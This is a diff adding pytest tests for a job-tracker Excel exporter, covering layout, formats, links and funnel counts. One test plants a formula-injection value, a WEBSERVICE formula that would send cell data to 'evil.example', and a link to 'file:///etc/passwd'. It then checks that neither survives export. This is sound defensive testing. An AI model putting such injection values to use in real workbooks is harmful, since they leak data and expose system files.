@@ -1,0 +1,151 @@
+from __future__ import annotations
+
+import shutil
+from datetime import date
+from pathlib import Path
+
+import pytest
+from openpyxl import load_workbook
+
+from landed_agent import ui
+from landed_agent.config import VaultPaths
+from landed_agent.errors import VaultError
+from landed_agent.excel_exporter import COLUMNS, export_tracker
+
+TEMPLATE = Path(__file__).resolve().parents[1] / "vault_template"
+
+
+@pytest.fixture
+def vault(tmp_path: Path) -> VaultPaths:
+    root = tmp_path / "vault"
+    shutil.copytree(TEMPLATE, root)
+    return VaultPaths.from_root(root)
+
+
+def test_exports_every_job_note_with_header_and_order(vault: VaultPaths) -> None:
+    result = export_tracker(vault, today=date(2026, 12, 19))
+    assert result.path == vault.tracker_xlsx
+    assert result.path.is_file()
+    job_files = [p for p in vault.jobs.glob("*.md") if not p.name.startswith("_")]
+    assert result.rows == len(job_files) == 6
+    assert sum(result.by_status.values()) == 6
+    assert set(result.by_status) >= {"Discovered", "Offer", "Ghosted"}  # zero rows included
+
+    wb = load_workbook(result.path)
+    assert wb.sheetnames == ["岗位总表", "漏斗统计"]
+    ws = wb["岗位总表"]
+    assert [c.value for c in ws[1]] == [spec.header for spec in COLUMNS]
+    assert ws.freeze_panes == "C2"
+    assert ws.auto_filter.ref == "A1:N7"
+    assert ws["A1"].fill.start_color.rgb.endswith("174A80")
+    # sorted by deadline ascending (None last): the Screen job (12-22) precedes the OA job (12-24)
+    deadlines = [ws.cell(row=r, column=6).value for r in range(2, 8)]
+    with_dates = [d for d in deadlines if d is not None]
+    assert with_dates == sorted(with_dates)
+    assert deadlines[: len(with_dates)] == with_dates
+
+
+def test_status_and_tier_conditional_formats_use_design_tokens(vault: VaultPaths) -> None:
+    ws = load_workbook(export_tracker(vault).path)["岗位总表"]
+    rules = {
+        str(rng.sqref): list(rule_list)
+        for rng, rule_list in ws.conditional_formatting._cf_rules.items()
+    }
+    status_rules = rules["E2:E7"]
+    formulas = {r.formula[0] for r in status_rules}
+    assert {f'"{s}"' for s in ui.STATUS_TOKENS} == formulas
+    oa = next(r for r in status_rules if r.formula[0] == '"OA"')
+    assert oa.dxf.fill.fgColor.rgb.endswith(ui.STATUS_TOKENS["OA"].excel_fill or "")
+    assert any(r.type == "dataBar" for r in rules["D2:D7"])
+    assert len(rules["F2:F7"]) == 3 and all("TODAY()" in r.formula[0] for r in rules["F2:F7"])
+    assert {r.formula[0] for r in rules["C2:C7"]} == {'"A"', '"B"', '"C"', '"Skip"'}
+
+
+def test_links_and_labels(vault: VaultPaths) -> None:
+    ws = load_workbook(export_tracker(vault).path)["岗位总表"]
+    note_links = [ws.cell(row=r, column=13).hyperlink.target for r in range(2, 8)]
+    assert all(t.startswith("obsidian://open?vault=vault&file=02_Jobs%2F") for t in note_links)
+    apply_cells = [ws.cell(row=r, column=12) for r in range(2, 8)]
+    assert all(c.value == "打开" and c.hyperlink.target.startswith("https://") for c in apply_cells)
+    comments = [ws.cell(row=r, column=6).comment for r in range(2, 8)]
+    assert any(c is not None and "OA" in c.text for c in comments)
+
+
+def test_funnel_sheet_counts_furthest_stage(vault: VaultPaths) -> None:
+    result = export_tracker(vault)
+    funnel = result.funnel
+    assert funnel["Discovered"] == 6
+    assert funnel["Discovered"] >= funnel["Tailored"] >= funnel["Applied"] >= funnel["Offer"]
+    ws = load_workbook(result.path)["漏斗统计"]
+    assert ws["A1"].value == "投递漏斗"
+    assert "只读派生" in ws["A2"].value
+    assert [ws.cell(row=r, column=1).value for r in range(5, 12)] == [
+        "Discovered",
+        "Tailored",
+        "Applied",
+        "OA",
+        "Screen",
+        "Onsite",
+        "Offer",
+    ]
+    assert len(ws._charts) == 1
+
+
+def test_empty_vault_and_missing_jobs_dir(vault: VaultPaths) -> None:
+    for note in vault.jobs.glob("*.md"):
+        if not note.name.startswith("_"):
+            note.unlink()
+    result = export_tracker(vault)
+    assert result.rows == 0
+    shutil.rmtree(vault.jobs)
+    with pytest.raises(VaultError) as info:
+        export_tracker(vault)
+    assert "setup.sh" in info.value.fix
+
+
+def test_never_reads_existing_workbook(vault: VaultPaths, monkeypatch: pytest.MonkeyPatch) -> None:
+    vault.tracker_xlsx.parent.mkdir(parents=True, exist_ok=True)
+    vault.tracker_xlsx.write_bytes(b"not an xlsx")
+
+    import openpyxl
+
+    def _boom(*_a: object, **_k: object) -> None:
+        raise AssertionError("exporter must never read the workbook back")
+
+    monkeypatch.setattr(openpyxl, "load_workbook", _boom)
+    result = export_tracker(vault)
+    assert result.path.read_bytes()[:2] == b"PK"  # replaced with a real xlsx
+    assert not list(result.path.parent.glob(".tracker-*"))
+
+
+def test_untrusted_text_never_becomes_a_formula(vault: VaultPaths) -> None:
+    from landed_agent import vault_io
+
+    note = next(vault.jobs.glob("2026-12-19_*.md"))
+    text = note.read_text(encoding="utf-8")
+    text = text.replace('location: "', 'location: "=WEBSERVICE(\\"https://evil.example/\\"&A3)', 1)
+    text = text.replace('apply_url: "', 'apply_url: "file:///etc/passwd#', 1)
+    note.write_text(text, encoding="utf-8")
+    vault_io.update_job(vault, str(note), role="=1+2\x0b role")
+    path = export_tracker(vault).path
+    ws = load_workbook(path)["岗位总表"]
+    cells = [c for row in ws.iter_rows() for c in row]
+    assert not [c.coordinate for c in cells if c.data_type == "f"]
+    roles = [c.value for c in cells if isinstance(c.value, str) and c.value.startswith("=1+2")]
+    assert roles == ["=1+2 role"]  # stored as text, control character stripped
+    assert not [c.hyperlink.target for c in cells if c.hyperlink and "file:" in c.hyperlink.target]
+
+
+def test_out_path_must_be_xlsx_and_outside_notes(vault: VaultPaths, tmp_path: Path) -> None:
+    with pytest.raises(VaultError):
+        export_tracker(vault, out=tmp_path / "tracker.csv")
+    with pytest.raises(VaultError):
+        export_tracker(vault, out=vault.jobs / "x.xlsx")
+    assert export_tracker(vault, out=tmp_path / "elsewhere.xlsx").path.is_file()
+
+
+def test_invalid_notes_are_reported_as_skipped(vault: VaultPaths) -> None:
+    broken = vault.jobs / "2026-12-30_Broken_Note.md"
+    broken.write_text("---\ntype: job\nstatus: Nope\n---\n", encoding="utf-8")
+    result = export_tracker(vault)
+    assert broken in result.skipped
